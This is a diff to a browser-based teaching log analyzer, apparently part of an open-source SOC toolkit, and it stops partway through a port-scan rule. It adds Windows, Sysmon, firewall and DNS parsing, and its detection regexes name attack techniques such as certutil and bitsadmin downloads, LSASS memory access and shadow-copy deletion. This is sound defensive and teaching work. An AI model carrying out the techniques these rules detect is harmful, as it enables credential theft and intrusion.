@@ -85,6 +85,7 @@ details.tune summary{cursor:pointer;font-weight:600;min-height:44px;display:flex
 .tunemsg{margin:10px 0 0;padding:10px 12px;border-radius:8px;background:var(--accent-soft);font-size:14px}
 .normtbl td,.normtbl th{text-align:left;padding:6px 8px;border-bottom:1px solid var(--line);vertical-align:top}
 .normtbl code{font-size:13px}
+.normtbl{table-layout:fixed;width:100%}.normtbl th:nth-child(1){width:24%}.normtbl th:nth-child(2){width:41%}.normtbl td{overflow-wrap:anywhere}
 #tbl tbody tr{cursor:pointer}
 #tbl tbody tr.normsel td{outline:2px solid var(--accent);outline-offset:-2px}
 .sliders{display:grid;grid-template-columns:repeat(auto-fit,minmax(220px,1fr));gap:14px;margin-top:6px}
@@ -171,14 +172,19 @@ footer a{color:var(--accent)}
     <p><b>Drop log files here</b> or</p>
     <label class="btn" style="display:inline-flex;align-items:center" for="file">Choose files</label>
     <input id="file" type="file" multiple accept=".log,.txt,.jsonl,.json,.csv,text/*" style="position:absolute;left:-9999px">
-    <p class="privacy">Supported: Linux syslog and auth.log, Apache/Nginx access logs, JSON lines, CSV with a timestamp column. Files are read in your browser and never uploaded anywhere.</p>
+    <p class="privacy">Supported: Linux syslog and auth.log, Apache/Nginx access logs, Windows Security, System and Sysmon events (JSON or CSV exports), firewall logs (UFW/iptables, pfSense, Windows Firewall), DNS logs (dnsmasq, BIND, Zeek), JSON lines, CSV with a timestamp column. Files are read in your browser and never uploaded anywhere.</p>
   </div>
   <div class="row" style="margin-top:12px">
     <span style="font-size:15px;color:var(--muted)">No logs handy? Try a sample:</span>
     <button data-sample="auth">Linux auth.log</button>
     <button data-sample="web">Web access log</button>
     <button data-sample="agent">AI agent log</button>
+    <button data-sample="winsec" title="Windows Security and System events exported as JSON">Windows Security</button>
+    <button data-sample="sysmon" title="Sysmon process, network and process-access events exported as JSON">Sysmon</button>
+    <button data-sample="firewall" title="Linux UFW firewall log from the gateway and file server">Firewall</button>
+    <button data-sample="dns" title="dnsmasq DNS query log">DNS</button>
     <button data-sample="noise" title="Normal admin activity that looks suspicious: backups, an internal scanner, an expired service-account password">Busy server (normal noise)</button>
+    <button data-sample="incident" title="One intrusion across Windows Security, Sysmon, firewall and DNS logs">Multi-source incident</button>
     <button class="primary" data-sample="all">Load all samples</button>
     <button id="clear">Clear</button>
   </div>
@@ -229,9 +235,11 @@ footer a{color:var(--accent)}
     <label>Brute-force time window: <output id="o-bfw">120</output> s<input type="range" id="p-bfw" min="30" max="900" step="30" value="120"></label>
     <label>404 errors to flag web scanning: <output id="o-nf">15</output><input type="range" id="p-nf" min="5" max="60" value="15"></label>
     <label>Web-scan time window: <output id="o-nfw">60</output> s<input type="range" id="p-nfw" min="30" max="600" step="30" value="60"></label>
+    <label>Ports to flag a port scan: <output id="o-ps">15</output><input type="range" id="p-ps" min="5" max="50" value="15"></label>
+    <label>Port-scan time window: <output id="o-psw">60</output> s<input type="range" id="p-psw" min="10" max="600" step="10" value="60"></label>
   </div>
-  <label style="display:block;margin-top:14px">Trusted sources (IP addresses or user names, separated by commas). The brute-force and web-scanning rules skip them.
-    <input type="text" id="p-allow" placeholder="e.g. 10.0.0.50, svc_backup" style="width:100%;margin-top:6px"></label>
+  <label style="display:block;margin-top:14px">Trusted sources (IP addresses, user names or domains, separated by commas). The brute-force, web-scanning, port-scan and DNS rules skip them.
+    <input type="text" id="p-allow" placeholder="e.g. 10.0.0.50, svc_backup, backup-vendor.example" style="width:100%;margin-top:6px"></label>
   <div id="tune-stats"></div>
 </details>
 
@@ -312,7 +320,7 @@ footer a{color:var(--accent)}
 </details>
 
 <footer>
-  The Log Analyzer is part of <a href="index.html">Open SOC SIEM</a>, alongside the <a href="simulator.html">Attack Simulator</a>, by Chisom Alozie. Cite as: Alozie, C. (2026). Open SOC SIEM (Version 2.3). Zenodo. https://doi.org/10.5281/zenodo.24690993. Licensed under the Apache License, Version 2.0. Detection rules are simple teaching rules, not a replacement for a production SIEM. Sample logs use reserved documentation IP ranges and invented hosts.
+  The Log Analyzer is part of <a href="index.html">Open SOC SIEM</a>, alongside the <a href="simulator.html">Attack Simulator</a>, by Chisom Alozie. Cite as: Alozie, C. (2026). Open SOC SIEM (Version 2.4). Zenodo. https://doi.org/10.5281/zenodo.24690993. Licensed under the Apache License, Version 2.0. Detection rules are simple teaching rules, not a replacement for a production SIEM. Sample logs use reserved documentation IP ranges and invented hosts.
 </footer>
 </div>
 
@@ -330,7 +338,7 @@ const $=s=>document.querySelector(s);
 const esc=s=>String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
 const MAX_LINES=300000, PAGE=100;
 const S={events:[],files:[],findings:[],flagged:new Set(),sel:null,ids:null,page:0,revealed:false,
-  p:{bf:5,bfw:120,nf:15,nfw:60,allow:''},normSel:null};
+  p:{bf:5,bfw:120,nf:15,nfw:60,ps:15,psw:60,allow:''},normSel:null};
 S.raw=[];S.lab=null;S.labAns=[];S.draftQ=[];S.customRules=[];S.editRule=null;
 try{S.customRules=JSON.parse(localStorage.getItem('oss-custom-rules')||'[]')||[];}catch(e){S.customRules=[];}
 function track(path,title){try{if(window.goatcounter&&window.goatcounter.count)window.goatcounter.count({path:path,title:title,event:true});}catch(e){}}
@@ -344,35 +352,86 @@ const RE_WEB=/^(\S+)\s\S+\s(\S+)\s\[([^\]]+)\]\s"(\S+)\s(\S+)[^"]*"\s(\d{3})\s(\
 const RE_IP=/\b(?:\d{1,3}\.){3}\d{1,3}\b/;
 function webTime(s){const m=s.match(/^(\d{2})\/([A-Z][a-z]{2})\/(\d{4}):(\d{2}):(\d{2}):(\d{2})\s?([+-]\d{4})?/);if(!m)return null;
   const z=m[7]?m[7].slice(0,3)+':'+m[7].slice(3):'Z';const d=new Date(`${m[3]}-${String(MON[m[2]]+1).padStart(2,'0')}-${m[1]}T${m[4]}:${m[5]}:${m[6]}${z}`);return isNaN(d)?null:d;}
-function anyTime(v){if(v==null||v==='')return null;if(typeof v==='number')return new Date(v>1e12?v:v*1000);const d=new Date(v);return isNaN(d)?null:d;}
+function anyTime(v){if(v==null||v==='')return null;if(typeof v==='string'&&/^\d{9,10}(\.\d+)?$/.test(v))v=Number(v);if(typeof v==='string'&&/^\/Date\((\d+)/.test(v))v=Number(v.match(/\d+/)[0]);if(typeof v==='number')return new Date(v>1e12?v:v*1000);const d=new Date(v);return isNaN(d)?null:d;}
 function pick(o,keys){for(const k of keys){if(o[k]!=null&&o[k]!=='')return o[k];}return null;}
 function splitCSV(line){const out=[];let cur='',q=false;for(let i=0;i<line.length;i++){const c=line[i];
   if(q){if(c==='"'){if(line[i+1]==='"'){cur+='"';i++;}else q=false;}else cur+=c;}
   else if(c==='"')q=true;else if(c===','){out.push(cur);cur='';}else cur+=c;}out.push(cur);return out;}
+const WIN_DESC={4624:'An account was successfully logged on',4625:'An account failed to log on',4634:'An account was logged off',4647:'User initiated logoff',4648:'A logon was attempted using explicit credentials',4672:'Special privileges assigned to new logon',4688:'A new process has been created',4697:'A service was installed in the system',4698:'A scheduled task was created',4720:'A user account was created',4722:'A user account was enabled',4724:'An attempt was made to reset an account password',4728:'A member was added to a security-enabled global group',4732:'A member was added to a security-enabled local group',4740:'A user account was locked out',4756:'A member was added to a security-enabled universal group',1102:'The audit log was cleared',104:'The System log file was cleared',7045:'A service was installed in the system',7036:'A service changed state'};
+const SYSMON_DESC={1:'Process creation',3:'Network connection',5:'Process terminated',7:'Image loaded',8:'CreateRemoteThread',10:'Process accessed',11:'File created',12:'Registry object added or deleted',13:'Registry value set',22:'DNS query'};
+const WIN_KEYS=['TargetUserName','SubjectUserName','MemberName','IpAddress','LogonType','WorkstationName','TaskName','ServiceName','ImagePath','ServiceFileName','NewProcessName','ParentProcessName','User','ParentImage','Image','CommandLine','SourceImage','TargetImage','GrantedAccess','SourceIp','DestinationIp','DestinationPort','QueryName','QueryResults','TargetFilename'];
+const cleanIP=v=>{v=v==null?'':String(v).trim();return !v||v==='-'||v==='::1'||v==='127.0.0.1'||!/[0-9a-f][.:]/i.test(v)?null:v.replace(/^::ffff:/,'');};
+function flatObj(o){const r=Object.assign({},o);
+  [o.EventData,o.event_data,o.winlog&&o.winlog.event_data].forEach(d=>{if(d&&typeof d==='object'&&!Array.isArray(d))Object.assign(r,d);});
+  if(o.winlog&&typeof o.winlog==='object'){if(r.EventID==null&&o.winlog.event_id!=null)r.EventID=o.winlog.event_id;if(!r.Channel&&o.winlog.channel)r.Channel=o.winlog.channel;if(!r.Computer&&o.winlog.computer_name)r.Computer=o.winlog.computer_name;}
+  if(o.event&&typeof o.event==='object'&&r.EventID==null&&o.event.code!=null)r.EventID=o.event.code;
+  if(o.dns&&typeof o.dns==='object'&&o.dns.question&&!r.query)r.query=o.dns.question.name;
+  return r;}
 function fromObject(o,file,raw){
-  const msg=pick(o,['message','msg','log','event','Message','description'])??JSON.stringify(o);
-  const ts=anyTime(pick(o,['ts','timestamp','@timestamp','time','TimeCreated','date','Date','datetime']));
-  const host=pick(o,['host','hostname','Computer','computer','agent']);
-  const ip=pick(o,['src_ip','source_ip','client_ip','ip','remote_addr','clientip','SourceAddress'])||(String(msg).match(RE_IP)||[])[0]||null;
+  o=flatObj(o);
+  const m0=pick(o,['message','msg','log','event','Message','description']);
+  let msg=typeof m0==='string'?m0:(m0!=null&&typeof m0!=='object'?String(m0):JSON.stringify(o));
+  const utc=o.UtcTime&&!o.TimeCreated&&/^\d{4}-\d{2}-\d{2} \d{2}:\d{2}:\d{2}(\.\d+)?$/.test(String(o.UtcTime))?String(o.UtcTime).replace(' ','T')+'Z':null;
+  const ts=anyTime(utc||pick(o,['ts','timestamp','@timestamp','time','TimeCreated','UtcTime','date','Date','datetime','Date and Time']));
+  const host=pick(o,['host','hostname','Computer','computer','MachineName','agent']);
+  const winCtx=o.Channel!=null||o.LogName!=null||o.ProviderName!=null||o.Computer!=null||o.MachineName!=null||o.winlog!=null||o.TimeCreated!=null;
+  const eidRaw=pick(o,['EventID','EventId','EventCode','Event ID'])??(winCtx?pick(o,['Id','event_id']):null);
+  if(eidRaw!=null&&/^\d{1,5}$/.test(String(eidRaw).trim())){
+    const id=Number(eidRaw),ch=String(pick(o,['Channel','LogName','channel','ProviderName','Provider','SourceName'])||'');
+    const sysmon=/sysmon/i.test(ch),desc=(sysmon?SYSMON_DESC:WIN_DESC)[id]||'';
+    const f={};WIN_KEYS.forEach(k=>{if(o[k]!=null&&o[k]!==''&&o[k]!=='-')f[k]=String(o[k]);});
+    const kv=Object.entries(f).map(([k,v])=>`${k}=${/\s/.test(v)&&!v.includes('"')?'"'+v+'"':v}`).join(' ');
+    const extra=typeof m0==='string'&&!desc?' '+m0.split(/\r?\n/)[0]:'';
+    msg=`EventID ${id}${sysmon?' (Sysmon)':''} ${desc}${desc?'.':''}${extra} ${kv}`.replace(/\s+/g,' ').trim();
+    const grp=[4728,4732,4756].includes(id);
+    const user=grp?(f.MemberName||f.SubjectUserName):(f.TargetUserName||f.User||f.SubjectUserName);
+    const ip=sysmon?cleanIP(f.SourceIp):cleanIP(f.IpAddress);
+    return {file,ts,host:host?String(host):'',type:sysmon?'sysmon':(/system/i.test(ch)||[7045,7036,104].includes(id)?'windows-system':'windows-security'),
+      ip,user:user||null,msg,raw,eid:id,f,proc:f.Image||f.NewProcessName||null,parent:f.ParentImage||f.ParentProcessName||null,
+      cmd:f.CommandLine||null,dst:cleanIP(f.DestinationIp),dport:f.DestinationPort?Number(f.DestinationPort):null,query:f.QueryName||null};}
+  const q=pick(o,['query','QueryName','dns.question.name','question']);
+  const dnsCtx=o.QueryName!=null||o['dns.question.name']!=null||o.qtype_name!=null||o.qtype!=null||o.rcode_name!=null||o['id.orig_h']!=null||(o.dns&&typeof o.dns==='object');
+  if(q&&typeof q==='string'&&dnsCtx&&/^[a-z0-9_-]+(\.[a-z0-9_-]+)+\.?$/i.test(q.trim())){const cip=cleanIP(pick(o,['id.orig_h','client_ip','src_ip','client','source_ip']));const qt=pick(o,['qtype_name','qtype','query_type'])||'';const rc=pick(o,['rcode_name','rcode','response_code'])||'';
+    return {file,ts,host:host?String(host):'',type:'dns',ip:cip,user:null,msg:`DNS query ${q}${qt?' ('+qt+')':''} from ${cip||'unknown'}${rc?' result '+rc:''}`,raw,query:String(q).replace(/\.$/,''),qtype:String(qt),rcode:String(rc)};}
+  const ip=pick(o,['src_ip','source_ip','client_ip','ip','remote_addr','clientip','SourceAddress','id.orig_h'])||(String(msg).match(RE_IP)||[])[0]||null;
   const extra=[o.tool_output,o.tool,o.dest,o.CommandLine,o.command].filter(Boolean).join(' ');
   return {file,ts,host:host?String(host):'',type:o.source||o.type||'json',ip,user:pick(o,['user','username','User']),msg:String(msg)+(extra?'  | '+extra:''),raw,
     path:o.path||o.url||null,status:o.status?Number(o.status):null,ua:o.user_agent||o.ua||null};
 }
+/* firewall and DNS lines inside syslog, plus Windows Firewall (pfirewall.log) lines */
+const RE_WINFW=/^(\d{4}-\d{2}-\d{2}) (\d{2}:\d{2}:\d{2}) (ALLOW|DROP) (\S+) (\S+) (\S+) (\S+) (\S+)(?:.*\b(SEND|RECEIVE)\b)?/;
+const isPrivIP=ip=>/^(10\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.|127\.|169\.254\.|fe80:|f[cd][0-9a-f]{2}:|::1$)/i.test(String(ip||''));
+function enrich(e){const m=e.msg||'';let r;
+  if(/\bSRC=\S+/.test(m)&&/\bDST=\S+/.test(m)){const g=k=>{const x=m.match(new RegExp('\\b'+k+'=(\\S*)'));return x?x[1]:'';};
+    const a=(m.match(/\[UFW (BLOCK|ALLOW|AUDIT|LIMIT BLOCK)\]/i)||m.match(/\b(BLOCK|DROP|REJECT|DENY|ACCEPT|ALLOW)\b/i)||[])[1]||'';
+    e.type='firewall';e.action=/BLOCK|DROP|REJECT|DENY/i.test(a)?'block':(a?'allow':'');e.ip=g('SRC');e.dst=g('DST');e.proto=g('PROTO');e.sport=Number(g('SPT'))||null;e.dport=Number(g('DPT'))||null;
+    e.msg=`Firewall ${e.action||'event'} ${e.proto} ${e.ip} -> ${e.dst}${e.dport?':'+e.dport:''}  | ${m}`;}
+  else if(/^filterlog$/i.test(e.type)){const c=m.split(',');if(c.length>21&&c[8]==='4'){e.type='firewall';e.action=/block|reject/i.test(c[6])?'block':'allow';e.proto=c[16];e.ip=c[18];e.dst=c[19];e.sport=Number(c[20])||null;e.dport=Number(c[21])||null;
+    e.msg=`Firewall ${e.action} ${e.proto} ${e.ip} -> ${e.dst}${e.dport?':'+e.dport:''} (${c[7]||''} on ${c[4]||''})  | ${m}`;}}
+  else if((r=m.match(/query\[(\w+)\]\s+(\S+)\s+from\s+(\S+)/))){e.type='dns';e.qtype=r[1];e.query=r[2].replace(/\.$/,'');e.ip=r[3];e.msg=`DNS query ${e.query} (${r[1]}) from ${r[3]}`;}
+  else if((r=m.match(/client (?:@\S+ )?([0-9a-f.:]+)#\d+ \(([^)]+)\): query: \S+ IN (\w+)/i))){e.type='dns';e.ip=r[1];e.query=r[2].replace(/\.$/,'');e.qtype=r[3];e.msg=`DNS query ${e.query} (${r[3]}) from ${r[1]}`;}
+  return e;}
 function parseText(text,file){
   const lines=text.split(/\r?\n/);let truncated=false;if(lines.length>MAX_LINES){lines.length=MAX_LINES;truncated=true;}
-  const out=[];let csvHead=null;const first=(lines.find(l=>l.trim())||'');
+  const out=[];let csvHead=null,zeek=null;const first=(lines.find(l=>l.trim())||'');
+  const zf=lines.find(l=>l.startsWith('#fields'));if(zf)zeek=zf.split('\t').slice(1);
   if(/,/.test(first)&&/(time|date|timestamp)/i.test(first)&&!first.trim().startsWith('{')&&!RE_WEB.test(first)&&!RE_SYS.test(first))csvHead=splitCSV(first).map(h=>h.trim());
   lines.forEach((line,i)=>{
     if(!line.trim())return; if(csvHead&&line===first)return;
+    if(/^#(fields|types|separator|set_separator|empty_field|unset_field|path|open|close|Version|Software|Time|Fields)\b/.test(line))return;
     let e=null,m;
-    if(csvHead){const v=splitCSV(line);const o={};csvHead.forEach((h,j)=>o[h]=v[j]);e=fromObject(o,file,line);e.type='csv';}
+    if(zeek&&line.includes('\t')){const v=line.split('\t'),o={};zeek.forEach((h,j)=>{if(v[j]!=null&&v[j]!=='-'&&v[j]!=='(empty)')o[h]=v[j];});e=fromObject(o,file,line);}
+    if(e){}else if(csvHead){const v=splitCSV(line);const o={};csvHead.forEach((h,j)=>o[h]=v[j]);e=fromObject(o,file,line);if(e.type==='json')e.type='csv';}
     else if(line.trim().startsWith('{')){try{e=fromObject(JSON.parse(line),file,line);}catch(_){}}
     if(!e&&(m=line.match(RE_WEB))){e={file,ts:webTime(m[3]),host:'',type:'web',ip:m[1],user:m[2]!=='-'?m[2]:null,method:m[4],path:m[5],status:Number(m[6]),ua:m[9]||'',msg:`${m[4]} ${m[5]} ${m[6]}${m[9]?'  UA: '+m[9]:''}`,raw:line};}
     if(!e&&(m=line.match(RE_SYS))){const d=new Date(YEAR,MON[m[1]],Number(m[2]),Number(m[3]),Number(m[4]),Number(m[5]));
       e={file,ts:d,host:m[6],type:m[7].replace(/\[.*$/,''),ip:(m[9].match(RE_IP)||[])[0]||null,msg:m[9],raw:line};}
+    if(!e&&(m=line.match(RE_WINFW))){const p=v=>Number(v)||null;e={file,ts:anyTime(m[1]+'T'+m[2]),host:'',type:'firewall',action:m[3]==='DROP'?'block':'allow',proto:m[4],ip:m[5],dst:m[6],sport:p(m[7]),dport:p(m[8]),
+      msg:`Firewall ${m[3]==='DROP'?'block':'allow'} ${m[4]} ${m[5]} -> ${m[6]}${p(m[8])?':'+m[8]:''}${m[9]?' ('+m[9]+')':''}  | Windows Firewall`,raw:line};}
     if(!e&&(m=line.match(RE_SYSISO))){e={file,ts:anyTime(m[1]),host:m[2],type:m[3],ip:(m[5].match(RE_IP)||[])[0]||null,msg:m[5],raw:line};}
     if(!e){const t=line.match(/\d{4}-\d{2}-\d{2}[T ]\d{2}:\d{2}:\d{2}/);e={file,ts:t?anyTime(t[0].replace(' ','T')):null,host:'',type:'text',ip:(line.match(RE_IP)||[])[0]||null,msg:line,raw:line};}
-    if(!e.user){const u=e.msg.match(/(?:for (?:invalid user |user )?|user[= ])([A-Za-z0-9._-]+)/);if(u)e.user=u[1];}
+    enrich(e);
+    if(!e.user&&e.eid==null&&e.type!=='firewall'&&e.type!=='dns'){const u=e.msg.match(/(?:for (?:invalid user |user )?|user[= ])([A-Za-z0-9._-]+)/);if(u)e.user=u[1];}
     e.line=i+1;out.push(e);
   });
   return {events:out,truncated};
@@ -390,7 +449,8 @@ function detect(){
   const E=S.events.map((e,i)=>({e,i})), F=[], p=S.p;
   const add=f=>{if(f.ids.length)F.push(f);};
   const allow=new Set(String(p.allow||'').split(/[\s,;]+/).map(x=>x.trim().toLowerCase()).filter(Boolean));
-  const trusted=x=>allow.size&&((x.e.ip&&allow.has(String(x.e.ip).toLowerCase()))||(x.e.user&&allow.has(String(x.e.user).toLowerCase())));
+  const trusted=x=>allow.size&&((x.e.ip&&allow.has(String(x.e.ip).toLowerCase()))||(x.e.user&&allow.has(String(x.e.user).toLowerCase()))
+    ||(x.e.query&&[...allow].some(a=>{const q=String(x.e.query).toLowerCase();return q===a||q.endsWith('.'+a);})));
   // 1 SSH brute force + 2 success after failures
   const fails=E.filter(x=>/Failed password|authentication failure|Invalid user|Failed publickey|failed to log ?on|\b4625\b/i.test(x.e.msg)&&x.e.ip&&x.e.ts&&!trusted(x));
   byKey(fails,x=>x.e.ip).forEach((list,ip)=>{
@@ -403,7 +463,7 @@ function detect(){
       next:`Check whether the same address ever logged in successfully (see the next finding if there is one). Look at which usernames it tried. Block the address, and make sure password login is disabled in favor of SSH keys.`});
       const users=new Set(list.map(x=>x.e.user).filter(Boolean));
       const last=list[list.length-1].e.ts;
-      const succ=E.filter(x=>x.e.ip===ip&&/Accepted (password|publickey)|session opened/i.test(x.e.msg)&&x.e.ts>=list[0].e.ts);
+      const succ=E.filter(x=>x.e.ip===ip&&(/Accepted (password|publickey)|session opened/i.test(x.e.msg)||x.e.eid===4624)&&x.e.ts>=list[0].e.ts);
       if(succ.length)add({rule:'ssh-success-after-fail',sev:'critical',title:`Successful login from ${ip} after repeated failures`,summary:`${ip} failed ${list.length} times, then logged in successfully${succ[0].e.user?' as '+succ[0].e.user:''}.`,ids:[...succ.map(x=>x.i),...list.slice(-3).map(x=>x.i)],
       tech:['T1078','Valid Accounts',ATT('T1078')],
       what:`The same address that was guessing passwords eventually got in. This is the moment a brute-force attempt turns into a compromise.`,
@@ -424,7 +484,7 @@ function detect(){
     next:`Check which account it was and whether that account logged in from an unusual address shortly before.`});
   // 4 new account
   add({rule:'new-user',sev:'high',title:'New local account created',summary:'A user account was added on the system.',
-    ids:E.filter(x=>/useradd|new user: name=|adduser/i.test(x.e.msg)).map(x=>x.i),
+    ids:E.filter(x=>/useradd|new user: name=|adduser/i.test(x.e.msg)||x.e.eid===4720&&x.e.type!=='sysmon').map(x=>x.i),
     tech:['T1136.001','Create Account: Local Account',ATT('T1136.001')],
     what:`A new user was created on the machine.`,why:`Attackers create their own account so they can come back later even if the original hole is closed. On a server where accounts rarely change, this deserves a look.`,
     next:`Confirm with the system owner whether this account was expected. Check who created it and what happened just before.`});
@@ -498,6 +558,104 @@ function detect(){
   add({rule:'ransomware',sev:'critical',title:'Ransomware behavior',summary:'Backup deletion or mass file renaming was observed.',ids:E.filter(x=>/vssadmin.*delete shadows|wbadmin delete|mass rename|\.locked\b|README_DECRYPT/i.test(x.e.msg)).map(x=>x.i),
     tech:['T1486','Data Encrypted for Impact',ATT('T1486')],
     what:`Shadow copies (Windows backups) were deleted, or many files were renamed to a new extension.`,why:`Ransomware deletes backups first so victims can't recover, then encrypts files.`,next:`Isolate the host immediately. Find the first suspicious event on it and work backwards to see how the attacker got in.`});
+
+  /* ---------- v2.4: Windows Security, Sysmon, firewall and DNS ---------- */
+  const fv=(x,k)=>String((x.e.f||{})[k]||'');
+  const WS=E.filter(x=>x.e.eid!=null&&x.e.type!=='sysmon'), SM=E.filter(x=>x.e.type==='sysmon');
+  const PROC_EV=E.filter(x=>x.e.proc&&(x.e.type==='sysmon'?x.e.eid===1:x.e.eid===4688));
+  add({rule:'rdp-external',sev:'high',title:'Remote Desktop login from the internet',summary:'A Windows account logged on over Remote Desktop (logon type 10) from a public IP address.',
+    ids:WS.filter(x=>x.e.eid===4624&&fv(x,'LogonType')==='10'&&x.e.ip&&!isPrivIP(x.e.ip)&&!trusted(x)).map(x=>x.i),
+    tech:['T1021.001','Remote Services: Remote Desktop Protocol',ATT('T1021.001')],
+    what:`Someone logged on to a Windows machine with Remote Desktop from an address outside the organization. Event 4624 records every successful logon, and logon type 10 means Remote Desktop.`,
+    why:`Remote Desktop exposed to the internet is one of the most common ways ransomware groups get in, usually with stolen or guessed passwords.`,
+    next:`Confirm with the account owner that the login was theirs. Check where the address is located, what the account did next, and whether Remote Desktop should be reachable from the internet at all (it should sit behind a VPN with multi-factor authentication).`});
+  add({rule:'win-admin-group',sev:'high',title:'Account added to an administrators group',summary:'A user was added to a privileged Windows group (events 4728, 4732 or 4756).',
+    ids:WS.filter(x=>[4728,4732,4756].includes(x.e.eid)&&/admin/i.test(fv(x,'TargetUserName'))).map(x=>x.i),
+    tech:['T1098','Account Manipulation',ATT('T1098')],
+    what:`An account was put into a group such as Administrators or Domain Admins. Members of these groups control the machine or the whole domain.`,
+    why:`Attackers who gain a foothold make their own account an administrator so they keep full control even if the first stolen password is changed.`,
+    next:`Check who made the change (SubjectUserName) and whether there is an approved request for it. If not, remove the account from the group and investigate the account that made the change.`});
+  add({rule:'log-cleared',sev:'critical',title:'Windows event log was cleared',summary:'The Security log (event 1102) or System log (event 104) was wiped.',
+    ids:WS.filter(x=>x.e.eid===1102||(x.e.eid===104&&x.e.type==='windows-system')).map(x=>x.i),
+    tech:['T1070.001','Indicator Removal: Clear Windows Event Logs',ATT('T1070.001')],
+    what:`Someone erased a Windows event log. Windows writes one last event to say the log was cleared, so the act itself is recorded.`,
+    why:`Administrators almost never need to clear the Security log. Attackers do it to hide what they did, usually at the end of an intrusion.`,
+    next:`Treat this as a sign of compromise. Find who cleared it (SubjectUserName), collect logs from other sources (your SIEM copy, Sysmon, firewall) for the period before the clearing, and check that logs are forwarded off the machine so they cannot be erased.`});
+  add({rule:'service-install',sev:'high',title:'New Windows service installed',summary:'A service was installed (event 7045 or 4697). Services start automatically and run with high privileges.',
+    ids:WS.filter(x=>x.e.eid===7045||x.e.eid===4697).map(x=>x.i),
+    tech:['T1543.003','Create or Modify System Process: Windows Service',ATT('T1543.003')],
+    what:`A new service was added to Windows. Software installers do this legitimately, but so do attackers, because a service restarts by itself after every reboot.`,
+    why:`A service whose program sits in a user folder, a temporary folder or C:\\Users\\Public, or that runs PowerShell, is a strong sign of persistence by an attacker.`,
+    next:`Look at the ImagePath. Check whether the program is signed and expected, who installed it, and what happened on the machine just before.`});
+  add({rule:'sched-task',sev:'medium',title:'Scheduled task created',summary:'A scheduled task was created (event 4698).',
+    ids:WS.filter(x=>x.e.eid===4698).map(x=>x.i),
+    tech:['T1053.005','Scheduled Task/Job: Scheduled Task',ATT('T1053.005')],
+    what:`A task was set to run automatically at a time or event.`,why:`Like services, scheduled tasks let malware start again after a reboot.`,
+    next:`Check what the task runs and who created it. Unknown tasks that run scripts from user folders deserve a closer look.`});
+  add({rule:'office-child',sev:'critical',title:'Office document started a command shell',summary:'Word, Excel, PowerPoint or Outlook launched PowerShell, cmd or another script host.',
+    ids:PROC_EV.filter(x=>/\\(winword|excel|powerpnt|outlook|onenote|msaccess|mspub)\.exe$/i.test(x.e.parent||'')&&/\\(cmd|powershell|pwsh|wscript|cscript|mshta|rundll32|regsvr32|certutil|bitsadmin)\.exe$/i.test(x.e.proc||'')).map(x=>x.i),
+    tech:['T1204.002','User Execution: Malicious File',ATT('T1204.002')],
+    what:`An Office program started a command-line or script program. Sysmon event 1 (or Windows event 4688) records each new process and the program that started it, called the parent.`,
+    why:`Documents should not open command shells. This parent and child pair is the classic sign of a malicious attachment: the user opened a document, and a macro in it started PowerShell.`,
+    next:`Find the document and the email it came in. Decode the command line, look for network connections and downloads right after, and isolate the machine if the command ran.`});
+  add({rule:'lolbin-download',sev:'high',title:'Built-in Windows tool used to download a file',summary:'certutil, bitsadmin or PowerShell download commands fetched a file from the internet.',
+    ids:PROC_EV.filter(x=>/certutil(\.exe)?\b.*(-urlcache|-split|-f\s+https?:)|bitsadmin(\.exe)?\b.*\/transfer|DownloadFile|DownloadString|Invoke-WebRequest|\biwr\s+http/i.test(x.e.cmd||x.e.msg)).map(x=>x.i),
+    tech:['T1105','Ingress Tool Transfer',ATT('T1105')],
+    what:`A tool that ships with Windows was used to download a file. Attackers like these "living off the land" tools because they are already installed and trusted.`,
+    why:`certutil is meant for certificates, not downloads. Using it with -urlcache to fetch a file from the internet is rarely legitimate.`,
+    next:`Find the downloaded file (the path is in the command line), get its hash, and check what ran it next.`});
+  add({rule:'lsass-access',sev:'critical',title:'Password theft from LSASS memory',summary:'A process opened LSASS, the Windows process that holds logon credentials, with memory-reading rights (Sysmon event 10).',
+    ids:SM.filter(x=>x.e.eid===10&&/\\lsass\.exe$/i.test(fv(x,'TargetImage'))&&/^0x(1010|1410|1438|143a|1fffff|1f3fff|1f1fff)$/i.test(fv(x,'GrantedAccess'))&&!/\\(MsMpEng|wininit|csrss|svchost|lsm|wmiprvse)\.exe$/i.test(fv(x,'SourceImage'))).map(x=>x.i),
+    tech:['T1003.001','OS Credential Dumping: LSASS Memory',ATT('T1003.001')],
+    what:`A program read the memory of LSASS, the Windows process that stores password hashes and logon tickets. Tools like Mimikatz do exactly this.`,
+    why:`With those credentials an attacker can log on to other machines as the victim, which is how one infected laptop turns into a domain-wide breach.`,
+    next:`Isolate the machine. Reset the passwords of every account that logged on to it, and watch for those accounts logging on elsewhere (see the brute-force and success-after-failure findings).`});
+  add({rule:'script-net',sev:'high',title:'Script engine connected to the internet',summary:'PowerShell, rundll32, mshta or a similar program made an outbound connection to a public address (Sysmon event 3).',
+    ids:SM.filter(x=>x.e.eid===3&&/\\(powershell|pwsh|rundll32|regsvr32|mshta|wscript|cscript|certutil)\.exe$/i.test(x.e.proc||'')&&x.e.dst&&!isPrivIP(x.e.dst)&&!trusted(x)).map(x=>x.i),
+    tech:['T1071.001','Application Layer Protocol: Web Protocols',ATT('T1071.001')],
+    what:`A scripting or system program connected to an address on the internet. Browsers and update services do this all day; PowerShell and rundll32 usually should not.`,
+    why:`Malware uses these programs to fetch its next stage or talk to its command-and-control server.`,
+    next:`Check the destination address in the firewall and DNS logs, see which process started the script engine, and block the address if it is not a known service.`});
+  // firewall
+  const FW=E.filter(x=>x.e.type==='firewall'&&x.e.ip&&x.e.ts);
+  byKey(FW.filter(x=>!trusted(x)&&x.e.dst&&x.e.dport),x=>x.e.ip+'>'+x.e.dst).forEach((list,key)=>{const [ip,dst]=key.split('>');list.sort((a,b)=>a.e.ts-b.e.ts);let j=0;const hits=new Set();
+    for(let i=0;i<list.length;i++){while(list[i].e.ts-list[j].e.ts>(p.psw||60)*1000)j++;const ports=new Set(list.slice(j,i+1).map(x=>x.e.dport));if(ports.size>=(p.ps||15))for(let k=j;k<=i;k++)hits.add(list[k].i);}
+    if(hits.size){const internal=isPrivIP(ip);add({rule:'port-scan',sev:internal?'high':'medium',title:`${internal?'Internal host':'Address'} ${ip} scanning ports on ${dst}`,summary:`${ip} tried ${new Set([...hits].map(i=>S.events[i].dport)).size} different ports on ${dst}, at least ${p.ps||15} of them within ${p.psw||60} seconds.`,ids:[...hits],
